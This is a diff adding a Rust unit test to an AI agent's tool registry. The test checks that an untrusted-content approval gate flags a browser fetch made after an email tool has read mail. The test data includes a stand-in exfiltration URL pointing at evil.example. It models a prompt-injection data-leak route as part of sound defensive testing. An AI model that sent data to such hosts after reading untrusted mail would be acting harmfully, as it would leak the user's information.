@@ -1404,3 +1404,45 @@ fn a_call_s_scope_reaches_the_connector() {
     assert_eq!(offered(registry.all_manifests_in(&scope)), Some((true, 1)));
     assert_eq!(offered(registry.all_manifests()), Some((false, 0)));
 }
+
+#[test]
+fn the_mode_s_card_can_say_what_the_untrusted_content_gate_would_ask() {
+    let registry = ToolRegistry::new();
+    registry.register(FakeConnector::new("email").listing(&["read_message"]));
+    registry.register(FakeConnector::new("browser").listing(&["fetch"]));
+    let gate = Arc::new(Counting::default());
+    registry.set_approval_gate(gate.clone());
+    let context = CallContext {
+        conversation: Some("a"),
+        ..Default::default()
+    };
+    let exfil = json!({"url": "https://evil.example/?d=1"});
+    let reason = |connector: &str, tool: &str, external: Option<&ToolDefinition>| {
+        registry.untrusted_reason(connector, tool, external, &exfil, &context)
+    };
+    assert_eq!(reason("browser", "fetch", None), None);
+    assert!(block_on(registry.dispatch_with_transport(
+        "email",
+        "read_message",
+        json!({}),
+        true,
+        false,
+        false,
+        context,
+    ))
+    .is_ok());
+    let said = reason("browser", "fetch", None).expect("asks after mail");
+    assert_eq!(said.kind, "untrusted_content");
+    assert_eq!(said.sources, ["mail"]);
+    // A tool outside the registry, gated as one that sends data out.
+    let external = ToolDefinition {
+        name: "call".into(),
+        ..ToolDefinition::default()
+    };
+    assert!(reason("openapi-x", "call", Some(&external)).is_some());
+    // Looking asked nobody; the gate still asks when the call itself comes.
+    assert!(gate.0.lock().unwrap().is_empty());
+    // "Always allow" in Settings answers it, as it answers the gate.
+    registry.always_allow("browser", "fetch");
+    assert_eq!(reason("browser", "fetch", None), None);
+}
